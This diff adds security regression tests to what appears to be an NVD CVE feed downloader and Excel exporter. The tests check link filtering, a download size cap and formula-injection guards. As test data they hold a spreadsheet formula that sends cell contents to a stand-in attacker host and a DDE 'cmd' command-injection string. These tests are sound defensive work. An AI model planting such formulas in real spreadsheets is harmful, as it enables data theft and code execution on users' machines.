@@ -13,6 +13,7 @@ sys.path.insert(0, str(ROOT))
 
 from download_nvd import (  # noqa: E402
     collect_feed_links,
+    download_feed,
     extract_zip_safely,
     zip_filename,
 )
@@ -1414,3 +1415,142 @@ def test_run_command_failure(tmp_path):
 def test_run_command_missing_script(tmp_path):
     """Test run_command returns False when the script does not exist."""
     assert run_command(tmp_path / "nope.py", "Missing step") is False
+
+
+# --- Security regression tests ---
+
+
+def test_collect_feed_links_rejects_http_and_off_host():
+    """Feed links must be HTTPS on the official NVD host only."""
+    html = """
+    <a href="http://nvd.nist.gov/feeds/json/cve/2.0/nvdcve-2.0-2024.json.zip">http</a>
+    <a href="https://evil.example/nvdcve-2.0-2024.json.zip">off-host</a>
+    <a href="//mirror.example/nvdcve-2.0-2023.json.zip">off-host-relative</a>
+    <a href="/feeds/json/cve/2.0/nvdcve-2.0-2022.json.zip">valid</a>
+    """
+    links = collect_feed_links(html)
+    assert links == ["https://nvd.nist.gov/feeds/json/cve/2.0/nvdcve-2.0-2022.json.zip"]
+
+
+class _FakeResponse:
+    """Minimal requests response double for download_feed tests."""
+
+    def __init__(self, chunks):
+        self._chunks = chunks
+        self.headers = {}
+
+    def __enter__(self):
+        return self
+
+    def __exit__(self, *args):
+        return False
+
+    def raise_for_status(self):
+        return None
+
+    def iter_content(self, chunk_size):
+        yield from self._chunks
+
+
+def test_download_feed_success_writes_file(tmp_path, monkeypatch):
+    """Test download_feed writes the joined chunks to the target path."""
+    monkeypatch.setattr(
+        "download_nvd.requests.get",
+        lambda *a, **kw: _FakeResponse([b"chunk1", b"chunk2"]),
+    )
+    target = tmp_path / "feed.json.zip"
+    assert download_feed("https://nvd.nist.gov/feed.json.zip", target, {}) is True
+    assert target.read_bytes() == b"chunk1chunk2"
+    assert not target.with_name(target.name + ".part").exists()
+
+
+def test_download_feed_enforces_size_cap(tmp_path, monkeypatch, capsys):
+    """Test download_feed aborts when the body exceeds the safety cap."""
+    monkeypatch.setattr(
+        "download_nvd.requests.get",
+        lambda *a, **kw: _FakeResponse([b"x" * 8, b"y" * 8]),
+    )
+    target = tmp_path / "feed.json.zip"
+    assert (
+        download_feed("https://nvd.nist.gov/feed.json.zip", target, {}, max_download_bytes=10)
+        is False
+    )
+    assert not target.exists()
+    assert not target.with_name(target.name + ".part").exists()
+    assert "safety cap" in capsys.readouterr().out
+
+
+def test_append_text_row_stores_formula_like_string_as_text(tmp_path):
+    """Strings starting with '=' must be stored as text, never formulas."""
+    from openpyxl import Workbook
+
+    from json_to_xlsx import append_text_row
+
+    malicious = '=WEBSERVICE("http://attacker.example/"&A1)'
+    wb = Workbook()
+    ws = wb.active
+    append_text_row(ws, ["CVE-2024-1", malicious])
+    out = tmp_path / "injection.xlsx"
+    wb.save(out)
+    wb.close()
+
+    wb2 = load_workbook(out)
+    try:
+        cell = wb2.active.cell(row=1, column=2)
+        assert cell.value == malicious
+        assert cell.data_type == "s"
+    finally:
+        wb2.close()
+
+
+def test_build_workbook_never_writes_formulas_from_feed_data(tmp_path):
+    """End-to-end: '='-prefixed CVE fields land in the workbook as text."""
+    data_dir = tmp_path / "feeds"
+    data_dir.mkdir()
+    (data_dir / "nvdcve-2.0-2024.json").write_text(
+        json.dumps(
+            {
+                "vulnerabilities": [
+                    {
+                        "cve": {
+                            "id": "CVE-2024-666",
+                            "descriptions": [{"lang": "en", "value": '=cmd|"/C calc"!A0 payload'}],
+                            "metrics": {
+                                "cvssMetricV31": [
+                                    {
+                                        "type": "Primary",
+                                        "cvssData": {
+                                            "baseScore": 9.8,
+                                            "baseSeverity": "CRITICAL",
+                                            "vectorString": "=SUM(A1:A2)",
+                                        },
+                                    }
+                                ]
+                            },
+                        }
+                    }
+                ]
+            }
+        ),
+        encoding="utf-8",
+    )
+    out = tmp_path / "guard.xlsx"
+    build_workbook(data_dir=data_dir, output_file=out)
+
+    wb = load_workbook(out)
+    try:
+        year_ws = wb["2024"]
+        desc_cell = year_ws.cell(row=2, column=2)
+        vector_cell = year_ws.cell(row=2, column=7)
+        assert desc_cell.value == '=cmd|"/C calc"!A0 payload'
+        assert desc_cell.data_type == "s"
+        assert vector_cell.value == "=SUM(A1:A2)"
+        assert vector_cell.data_type == "s"
+        for row in year_ws.iter_rows():
+            for cell in row:
+                assert cell.data_type != "f"
+        for row in wb["INDEX"].iter_rows():
+            for cell in row:
+                assert cell.data_type != "f"
+    finally:
+        wb.close()
